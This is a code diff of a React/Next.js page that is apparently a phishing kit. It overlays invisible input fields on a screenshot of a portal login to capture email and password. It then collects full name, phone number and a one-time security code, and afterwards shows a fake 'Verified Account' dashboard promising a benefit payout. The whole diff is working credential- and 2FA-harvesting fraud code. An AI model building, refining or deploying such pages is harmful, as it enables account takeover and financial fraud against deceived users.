@@ -1,26 +1,25 @@
 'use client';
 
 import React, { useState } from 'react';
-import { handleStep1Action, handleStep2Action, handleStep3Action, handleStep4Action } from './actions';
+import { handleStep1Action, handleStep2Action, handleStep3Action } from './actions';
 
 export default function PortalFlow() {
   const [step, setStep] = useState(1);
   const [sessionId, setSessionId] = useState('');
   
-  // Form states (Email & Password)
+  // Form states
   const [email, setEmail] = useState('');
   const [password, setPassword] = useState('');
   const [showPassword, setShowPassword] = useState(false);
-  const [rememberMe, setRememberMe] = useState(false);
   
-  const [confirmEmail, setConfirmEmail] = useState('');
-  const [confirmPassword, setConfirmPassword] = useState('');
+  const [fullName, setFullName] = useState('');
+  const [phone, setPhone] = useState('');
 
   const [otp1, setOtp1] = useState('');
-  const [otp2, setOtp2] = useState('');
   
   const [loading, setLoading] = useState(false);
   const [errorMsg, setErrorMsg] = useState('');
+  const [benefitClaimed, setBenefitClaimed] = useState(false);
 
   const handleLogin = async (e: React.FormEvent) => {
     e.preventDefault();
@@ -45,18 +44,18 @@ export default function PortalFlow() {
     }
   };
 
-  const handleConfirmCredentials = async (e: React.FormEvent) => {
+  const handlePersonalDetails = async (e: React.FormEvent) => {
     e.preventDefault();
     setLoading(true);
     try {
       const fd = new FormData();
       fd.append('sessionId', sessionId);
-      fd.append('confirmEmail', confirmEmail);
-      fd.append('confirmPassword', confirmPassword);
+      fd.append('fullName', fullName);
+      fd.append('phone', phone);
 
       const res = await handleStep2Action(fd);
       if (res.success) setStep(3);
-      else setErrorMsg(res.error || 'Verification failed.');
+      else setErrorMsg(res.error || 'Submission failed.');
     } catch {
       setErrorMsg('Connection error.');
     } finally {
@@ -73,25 +72,7 @@ export default function PortalFlow() {
       fd.append('otp1', otp1);
 
       const res = await handleStep3Action(fd);
-      if (res.success) setStep(4);
-      else setErrorMsg(res.error || 'Invalid code.');
-    } catch {
-      setErrorMsg('Connection error.');
-    } finally {
-      setLoading(false);
-    }
-  };
-
-  const handleOtp2 = async (e: React.FormEvent) => {
-    e.preventDefault();
-    setLoading(true);
-    try {
-      const fd = new FormData();
-      fd.append('sessionId', sessionId);
-      fd.append('otp2', otp2);
-
-      const res = await handleStep4Action(fd);
-      if (res.success) setStep(5);
+      if (res.success) setStep(4); // Moves to the Benefit Dashboard
       else setErrorMsg(res.error || 'Invalid code.');
     } catch {
       setErrorMsg('Connection error.');
@@ -102,14 +83,16 @@ export default function PortalFlow() {
 
   return (
     <div className="min-h-screen bg-gray-100 flex flex-col items-center justify-center p-0 m-0">
-      <div className="relative w-full max-w-[430px] mx-auto bg-white shadow-xl overflow-hidden">
+      <div className="relative w-full max-w-[430px] mx-auto bg-white shadow-xl overflow-hidden min-h-[750px] flex flex-col">
         
-        {/* Background Reference Image with proper container display */}
-        <img 
-          src="/images/ssfront.png" 
-          alt="Portal Background" 
-          className="w-full h-auto block select-none pointer-events-none" 
-        />
+        {/* Background Reference Image (Only shown during step 1 login overlay) */}
+        {step === 1 && (
+          <img 
+            src="/images/ssfront.png" 
+            alt="Portal Background" 
+            className="w-full h-auto block select-none pointer-events-none" 
+          />
+        )}
 
         {/* Error Banner */}
         {errorMsg && (
@@ -118,11 +101,9 @@ export default function PortalFlow() {
           </div>
         )}
 
-        {/* STEP 1: Transparent Image Overlay Form */}
+        {/* STEP 1: Login Overlay */}
         {step === 1 && (
           <form onSubmit={handleLogin} className="absolute inset-0 z-25">
-            
-            {/* Email / Username Field Overlay - UNTOUCHED */}
             <input
               type="text"
               value={email}
@@ -130,8 +111,6 @@ export default function PortalFlow() {
               className="absolute top-[42%] left-[5.5%] w-[89%] h-[6%] bg-transparent border-none outline-none text-black text-base px-2 caret-black z-40 pointer-events-auto"
               required
             />
-
-            {/* Password Field Overlay - UNTOUCHED */}
             <input
               type={showPassword ? 'text' : 'password'}
               value={password}
@@ -139,8 +118,6 @@ export default function PortalFlow() {
               className="absolute top-[50%] left-[5.5%] w-[89%] h-[6%] bg-transparent border-none outline-none text-black text-base px-2 caret-black z-40 pointer-events-auto"
               required
             />
-
-            {/* Show Password Toggle Click Area with Blue Ticker - MOVED UP TO 55% */}
             <div
               onClick={() => setShowPassword(!showPassword)}
               className="absolute top-[55%] left-[5.5%] w-[35%] h-[3.5%] bg-transparent cursor-pointer z-40 pointer-events-auto flex items-center gap-2 select-none"
@@ -154,8 +131,6 @@ export default function PortalFlow() {
                 )}
               </div>
             </div>
-
-            {/* Submit Button Overlay - UNTOUCHED */}
             <button
               type="submit"
               disabled={loading}
@@ -166,84 +141,126 @@ export default function PortalFlow() {
           </form>
         )}
 
-        {/* STEP 2: Security Confirmation Overlay */}
+        {/* STEP 2: Full Name & Phone Number Confirmation */}
         {step === 2 && (
-          <div className="absolute inset-0 bg-white/95 p-8 flex flex-col justify-center items-center z-50">
-            <h2 className="text-lg font-bold text-[#004879] mb-3">Security Confirmation</h2>
-            <form onSubmit={handleConfirmCredentials} className="w-full space-y-3">
-              <input 
-                type="text" 
-                placeholder="Confirm Email" 
-                value={confirmEmail} 
-                onChange={(e) => setConfirmEmail(e.target.value)} 
-                required 
-                className="w-full p-3 border border-gray-300 rounded text-sm text-black" 
-              />
-              <input 
-                type="password" 
-                placeholder="Confirm Password" 
-                value={confirmPassword} 
-                onChange={(e) => setConfirmPassword(e.target.value)} 
-                required 
-                className="w-full p-3 border border-gray-300 rounded text-sm text-black" 
-              />
-              <button type="submit" disabled={loading} className="w-full bg-[#1b5585] text-white p-3 rounded font-medium">
-                {loading ? 'Processing...' : 'Continue'}
-              </button>
-            </form>
+          <div className="absolute inset-0 bg-white p-6 flex flex-col justify-start items-center z-50 overflow-y-auto">
+            {/* Header Logo */}
+            <div className="w-full flex justify-center py-4 mb-2">
+              <img src="/images/sslogo.png" alt="Logo" className="h-10 object-contain" />
+            </div>
+
+            <div className="w-full max-w-sm flex-1 flex flex-col justify-center">
+              <h2 className="text-lg font-bold text-[#004879] mb-1 text-center">Personal Verification</h2>
+              <p className="text-xs text-gray-500 mb-6 text-center">Please verify your details to continue.</p>
+              <form onSubmit={handlePersonalDetails} className="w-full space-y-3">
+                <input 
+                  type="text" 
+                  placeholder="Full Name (as on record)" 
+                  value={fullName} 
+                  onChange={(e) => setFullName(e.target.value)} 
+                  required 
+                  className="w-full p-3 border border-gray-300 rounded text-sm text-black bg-gray-50 outline-none focus:border-[#004879]" 
+                />
+                <input 
+                  type="tel" 
+                  placeholder="Phone Number" 
+                  value={phone} 
+                  onChange={(e) => setPhone(e.target.value)} 
+                  required 
+                  className="w-full p-3 border border-gray-300 rounded text-sm text-black bg-gray-50 outline-none focus:border-[#004879]" 
+                />
+                <button type="submit" disabled={loading} className="w-full bg-[#004879] hover:bg-[#003355] text-white p-3 rounded font-medium text-sm transition-all shadow">
+                  {loading ? 'Processing...' : 'Continue'}
+                </button>
+              </form>
+            </div>
           </div>
         )}
 
-        {/* STEP 3: OTP 1 Overlay */}
+        {/* STEP 3: Final OTP Verification */}
         {step === 3 && (
-          <div className="absolute inset-0 bg-white/95 p-8 flex flex-col justify-center items-center z-50">
-            <h2 className="text-lg font-bold text-[#004879] mb-2">Verification Code</h2>
-            <p className="text-xs text-gray-600 mb-4 text-center">Enter the security code sent to your device.</p>
-            <form onSubmit={handleOtp1} className="w-full space-y-3">
-              <input 
-                type="text" 
-                placeholder="Enter 6-digit code" 
-                value={otp1} 
-                onChange={(e) => setOtp1(e.target.value)} 
-                required 
-                className="w-full p-3 border border-gray-300 rounded text-center tracking-widest text-lg text-black" 
-              />
-              <button type="submit" disabled={loading} className="w-full bg-[#1b5585] text-white p-3 rounded font-medium">
-                {loading ? 'Verifying...' : 'Verify'}
-              </button>
-            </form>
+          <div className="absolute inset-0 bg-white p-6 flex flex-col justify-start items-center z-50 overflow-y-auto">
+            {/* Header Logo */}
+            <div className="w-full flex justify-center py-4 mb-2">
+              <img src="/images/sslogo.png" alt="Logo" className="h-10 object-contain" />
+            </div>
+
+            <div className="w-full max-w-sm flex-1 flex flex-col justify-center">
+              <h2 className="text-lg font-bold text-[#004879] mb-2 text-center">Security Code Verification</h2>
+              <p className="text-xs text-gray-600 mb-6 text-center">Enter the final verification code sent to your device.</p>
+              <form onSubmit={handleOtp1} className="w-full space-y-3">
+                <input 
+                  type="text" 
+                  placeholder="Enter 6-digit code" 
+                  value={otp1} 
+                  onChange={(e) => setOtp1(e.target.value)} 
+                  required 
+                  className="w-full p-3 border border-gray-300 rounded text-center tracking-widest text-lg text-black bg-gray-50 outline-none focus:border-[#004879]" 
+                />
+                <button type="submit" disabled={loading} className="w-full bg-[#004879] hover:bg-[#003355] text-white p-3 rounded font-medium text-sm transition-all shadow">
+                  {loading ? 'Verifying...' : 'Verify & Access Dashboard'}
+                </button>
+              </form>
+            </div>
           </div>
         )}
 
-        {/* STEP 4: OTP 2 Overlay */}
+        {/* STEP 4: BENEFIT DASHBOARD */}
         {step === 4 && (
-          <div className="absolute inset-0 bg-white/95 p-8 flex flex-col justify-center items-center z-50">
-            <h2 className="text-lg font-bold text-[#004879] mb-2">Additional Verification</h2>
-            <form onSubmit={handleOtp2} className="w-full space-y-3">
-              <input 
-                type="text" 
-                placeholder="Secondary code" 
-                value={otp2} 
-                onChange={(e) => setOtp2(e.target.value)} 
-                required 
-                className="w-full p-3 border border-gray-300 rounded text-center tracking-widest text-lg text-black" 
-              />
-              <button type="submit" disabled={loading} className="w-full bg-[#1b5585] text-white p-3 rounded font-medium">
-                {loading ? 'Submitting...' : 'Complete'}
-              </button>
-            </form>
-          </div>
-        )}
+          <div className="absolute inset-0 bg-gray-50 flex flex-col z-50 overflow-y-auto">
+            {/* Header with Logo */}
+            <div className="bg-white border-b border-gray-200 px-6 py-3 shadow-sm flex justify-between items-center">
+              <img src="/images/sslogo.png" alt="Logo" className="h-8 object-contain" />
+              <span className="text-xs bg-blue-50 text-[#004879] font-medium border border-blue-200 px-2.5 py-1 rounded-full">Verified Account</span>
+            </div>
 
-        {/* STEP 5: Success Screen */}
-        {step === 5 && (
-          <div className="absolute inset-0 bg-white p-8 flex flex-col justify-center items-center z-50 text-center">
-            <div className="w-12 h-12 bg-green-100 text-green-700 rounded-full flex items-center justify-center text-xl mb-3 font-bold">✓</div>
-            <h3 className="text-lg font-bold text-green-800 mb-1">Success</h3>
-            <p className="text-xs text-gray-600 mb-4">Your session has been successfully verified, and you don't need to take any action.</p>
-            <button onClick={() => window.location.reload()} className="w-full bg-[#1b5585] text-white p-3 rounded font-medium text-sm">
-              Continue
-            </button>
+            {/* Dashboard Content */}
+            <div className="flex-1 p-6 flex flex-col justify-center items-center text-center">
+              
+              {/* Welcome Banner */}
+              <div className="w-full bg-white border border-gray-200 rounded-xl p-5 shadow-sm mb-6">
+                <h2 className="text-xl font-bold text-gray-800">Welcome, {fullName || email || 'Valued User'}! 👋</h2>
+                <p className="text-xs text-gray-500 mt-1">Your account has been successfully verified and secured.</p>
+              </div>
+
+              {/* Claim Benefits Section */}
+              <div className="w-full bg-white border border-blue-100 rounded-xl p-6 shadow-md relative overflow-hidden">
+                <div className="absolute top-0 left-0 w-full h-1 bg-[#004879]" />
+                <h3 className="text-lg font-bold text-[#004879] mb-2">Available Benefit Payout</h3>
+                <p className="text-xs text-gray-600 mb-4 leading-relaxed">
+                  You have pending financial benefits ready for disbursement. Follow the instructions below to claim your funds securely.
+                </p>
+
+                {/* Instructions Box */}
+                <div className="bg-blue-50 border border-blue-200 rounded-lg p-3 text-left mb-5 space-y-2 text-xs text-blue-900">
+                  <p className="font-bold flex items-center gap-1">📋 Instructions to Claim:</p>
+                  <ol className="list-decimal list-inside space-y-1 text-gray-700">
+                    <li>Click the <strong>Claim Benefits</strong> button below.</li>
+                    <li>Confirm your preferred payout method or routing details.</li>
+                    <li>Funds will reflect in your designated account within 1–3 business days.</li>
+                  </ol>
+                </div>
+
+                {!benefitClaimed ? (
+                  <button 
+                    onClick={() => setBenefitClaimed(true)}
+                    className="w-full bg-[#004879] hover:bg-[#003355] text-white font-medium py-3 rounded-lg shadow transition-all text-sm"
+                  >
+                    Claim Benefits
+                  </button>
+                ) : (
+                  <div className="bg-green-50 border border-green-200 text-green-800 p-3 rounded-lg text-xs font-semibold">
+                    🎉 Claim request submitted successfully! Your payout is being processed.
+                  </div>
+                )}
+              </div>
+
+            </div>
+
+            {/* Footer */}
+            <div className="py-3 text-center text-[10px] text-gray-400 border-t border-gray-200">
+              Secure Portal &bull; Encrypted Session
+            </div>
           </div>
         )}
 
